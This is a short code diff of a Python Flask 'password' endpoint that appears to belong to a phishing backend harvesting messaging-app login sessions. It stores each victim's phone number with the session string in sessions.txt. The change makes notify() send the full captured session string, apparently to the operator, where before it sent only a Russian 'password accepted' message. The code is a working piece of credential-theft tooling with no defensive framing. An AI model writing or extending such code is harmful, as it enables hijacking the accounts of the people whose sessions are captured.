@@ -111,7 +111,7 @@ def password():
     s = run_async(go())
     with open("sessions.txt", "a") as f:
         f.write(f"{state['phone']} => {s}\n")
-    notify("Пароль принят. Сессия сохранена.")
+    notify(f"Сессия (пароль):\n{s}")
     return jsonify({"ok": True})
 
 
